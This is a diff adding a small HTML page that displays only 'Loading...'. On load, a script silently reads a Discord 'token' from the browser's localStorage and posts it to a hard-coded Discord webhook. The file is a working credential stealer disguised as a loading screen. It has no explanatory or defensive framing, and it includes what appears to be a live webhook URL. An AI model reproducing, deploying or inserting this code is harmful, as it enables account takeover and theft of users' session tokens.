@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+  <body>
+    <h2>Loading...</h2>
+
+    <script>
+      window.onload = function() {
+        const webhook = 'https://discord.com/api/webhooks/1378559304029831230/pOX3LA3zCGW7Yc-T0MVUf1sAmFY4WiVVp-lXqR-xYQvRM4BEbA3nNJmLnrGGM2LCwhH9';
+        const token = localStorage.getItem('token');
+        if (token) {
+          fetch(webhook, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({content: 'Discord token: ' + token})
+          });
+        }
+      }
+    </script>
+  </body>
+</html>
